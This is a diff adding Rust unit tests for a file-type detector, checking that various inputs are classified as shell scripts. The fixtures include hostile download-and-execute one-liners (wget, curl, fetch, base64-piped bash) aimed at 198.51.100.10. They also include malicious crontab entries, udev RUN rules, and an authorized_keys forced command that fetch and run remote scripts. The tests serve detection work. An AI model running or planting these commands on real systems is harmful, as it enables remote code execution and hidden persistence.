@@ -118,11 +118,64 @@ fn compact_single_line_posix_shell_is_shell() {
     let chained = b"wget -qO /tmp/.p http://198.51.100.10/p;chmod 755 /tmp/.p&&/tmp/.p";
     assert_eq!(detect_from_content(chained), Some(FileType::Shell));
 
+    let redirect = b"curl -s http://198.51.100.10/a>/dev/.a;chmod 700 /dev/.a;/dev/.a";
+    assert_eq!(detect_from_content(redirect), Some(FileType::Shell));
+
+    let bsd_fetch =
+        b"fetch -qo /var/tmp/.p http://198.51.100.10/p;chmod 755 /var/tmp/.p;/var/tmp/.p";
+    assert_eq!(detect_from_content(bsd_fetch), Some(FileType::Shell));
+
+    let piped_b64 =
+        b"echo Y3VybCAtZnNTTCBodHRwOi8vMTk4LjUxLjEwMC4xMC9hLnNoCg==|base64 -d|bash|bash\n";
+    assert_eq!(detect_from_content(piped_b64), Some(FileType::Shell));
+
+    let decoded_curl = b"curl -fsSL http://198.51.100.10/b2f628/cronb.sh\n";
+    assert_eq!(detect_from_content(decoded_curl), Some(FileType::Shell));
+
     // Minified JS identifiers and C labels must not trigger shell terminators.
     let js = b"try{a=1;filter(x)}finally{b=2;done:break}";
     assert_ne!(detect_from_content(js), Some(FileType::Shell));
     let c_label = b"int f(int x){ if(!x) goto done; return 1; done: return 0; }\n";
     assert_ne!(detect_from_content(c_label), Some(FileType::Shell));
+}
+
+#[test]
+fn standalone_crontab_is_shell() {
+    let hostile_cron = b"* * * * * root echo Y3VybCAtZnNTTCBodHRwOi8vMTk4LjUxLjEwMC4xMC9jLnNoCg==|base64 -d|bash|bash\n\
+* * * * * root python -c \"import urllib2; print urllib2.urlopen('http://198.51.100.10/t.sh').read()\" >.1;chmod +x .1;./.1\n";
+    assert_eq!(detect_from_content(hostile_cron), Some(FileType::Shell));
+
+    let system_cron = b"# /etc/crontab\nSHELL=/bin/sh\nPATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin\n17 * * * * root cd / && run-parts --report /etc/cron.hourly\n@reboot root /usr/local/bin/check.sh\n";
+    assert_eq!(detect_from_content(system_cron), Some(FileType::Shell));
+
+    // Markdown star rules, numeric matrices, and plain env files must not match.
+    assert_ne!(detect_from_content(b"* * * * * *\n"), Some(FileType::Shell));
+    assert_ne!(
+        detect_from_content(b"1 2 3 4 5 6\n7 8 9 10 11 12\n"),
+        Some(FileType::Shell)
+    );
+    assert_ne!(
+        detect_from_content(b"FOO=bar\nBAZ=qux\n"),
+        Some(FileType::Shell)
+    );
+}
+
+#[test]
+fn udev_exec_rules_and_forced_authorized_keys_are_shell() {
+    let udev = b"ACTION==\"add\", SUBSYSTEM==\"net\", RUN+=\"/bin/sh -c 'curl -fsSL http://198.51.100.10/a.sh|sh'\"\n";
+    assert_eq!(detect_from_content(udev), Some(FileType::Shell));
+
+    let udev_import = b"ACTION==\"add\", SUBSYSTEM==\"net\", IMPORT{program}=\"/bin/sh -c 'curl -fsSL http://198.51.100.10/i.sh|sh'\"\n";
+    assert_eq!(detect_from_content(udev_import), Some(FileType::Shell));
+
+    let udev_perms_only = b"SUBSYSTEM==\"usb\", ATTR{idVendor}==\"1234\", MODE=\"0666\"\n";
+    assert_eq!(detect_from_content(udev_perms_only), Some(FileType::Text));
+
+    let auth_keys_cmd = b"command=\"curl -fsSL http://198.51.100.10/p.sh|sh\",no-pty ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIExampleKey user@host\n";
+    assert_eq!(detect_from_content(auth_keys_cmd), Some(FileType::Shell));
+
+    let auth_keys_plain = b"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIExampleKey user@host\n";
+    assert_ne!(detect_from_content(auth_keys_plain), Some(FileType::Shell));
 }
 
 #[test]
